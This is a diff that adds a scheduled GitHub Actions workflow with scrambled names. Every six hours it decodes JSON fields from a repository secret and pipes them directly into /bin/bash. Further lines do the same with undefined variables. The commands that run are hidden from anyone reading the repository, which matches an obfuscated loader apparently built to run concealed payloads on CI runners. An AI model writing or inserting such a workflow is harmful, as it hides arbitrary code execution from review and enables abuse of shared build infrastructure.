@@ -1,0 +1,22 @@
+name: feiqidongxu
+on:
+  workflow_dispatch:
+  schedule:
+    - cron: '34 1/6 * * *'
+jobs:
+  build:
+    runs-on: ubuntu-latest
+
+    steps:
+      - uses: actions/checkout@v4
+      - name: feiqidongxu
+        env:
+          nyih1439: ${{ secrets.nyih1439 }}
+        run: |
+          echo $nyih1439 | jq -r .bft65 | /bin/bash
+          echo $sftmk4 | jq -r .bhb4978 | /bin/bash
+          echo $r77 | jq -r .x6 | /bin/bash
+          echo $f37 | jq -r .hotx49 | /bin/bash
+          echo $vrhq88675 | jq -r .a8571 | /bin/bash
+          echo $qpnu16 | jq -r .ymlt641 | /bin/bash
+
